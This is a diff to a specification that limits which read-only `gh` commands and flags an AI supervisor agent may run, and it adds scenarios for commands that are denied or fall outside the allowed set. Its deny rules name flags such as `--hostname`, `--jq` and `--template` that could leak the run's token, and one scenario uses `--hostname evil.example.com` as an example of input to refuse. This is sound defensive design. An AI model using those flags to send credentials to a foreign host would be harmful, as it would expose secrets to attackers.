@@ -240,7 +240,12 @@ instructions in its system prompt, and MUST be
 refused any other command when it tries to run it,
 with the reason, by a hook that applies the same
 check as the one on the log; when the hook can't
-run, no `gh` command may. A call the CLI reports as
+run, no `gh` command may. For an opencode run, that
+file's permission patterns MUST stop, before it runs,
+any command outside the set and any redirect,
+variable, substitution, quote, `=`, `--jq`, `--template`,
+`--hostname` or `--web`; the check on the log then
+covers the rest. A call either CLI reports as
 denied did not run and is not held against the
 answer. A brief MUST NOT name a command outside the
 set.
@@ -263,14 +268,20 @@ be mis-parsed as a flag. Anything else MUST be
 refused before the command runs. Flags are
 bounded the same way: beyond `-R owner/repo`
 and the command's positional id or number,
-only `--log-failed` (on `gh run view`),
-`--branch main` (on `gh run list`) and `--comments`
-(on `gh pr view` and `gh issue view`) are allowed
-— the flags the opencode supervisor's own
-instructions use. Every other flag MUST be
+only flags that choose what is read are allowed, each
+on the commands that take it and each value checked:
+`--comments` (`gh pr view`, `gh issue view`),
+`--json` with a comma-separated list of field names
+(every command but `gh pr checks` and `gh pr diff`),
+`--state` and `--limit` (`gh pr list`, `gh issue
+list`), `--name-only` (`gh pr diff`), `--job`, `--log`
+and `--log-failed` (`gh run view`), and `--branch`,
+`--workflow` and `--limit` (`gh run list`). The
+instructions MUST name exactly these flags. Every other flag MUST be
 refused, explicitly including `--hostname`
 (it would send the run's token to a foreign
-host), `--jq`, `--template`, `--field`, and
+host), `--jq` and `--template` (both can print the
+environment, where the token is), `--field`, and
 any flag that writes output to a file or
 changes the target host. Commands
 MUST be executed as an argument vector,
@@ -329,6 +340,21 @@ be refused.
   --hostname evil.example.com`
 - **WHEN** the answer is validated
 - **THEN** it is refused before any `gh` runs
+
+#### Scenario: Command opencode ran outside the set
+
+- **GIVEN** an opencode supervisor run whose log has a
+  finished bash call outside the set
+- **WHEN** the answer is validated
+- **THEN** it is refused, and the one retry names the
+  command
+
+#### Scenario: Command opencode denied
+
+- **GIVEN** an opencode supervisor run whose log has a
+  bash call its permission rules denied
+- **WHEN** the answer is validated
+- **THEN** the call is not held against the answer
 
 ### Requirement: Retry resumes the same session
 
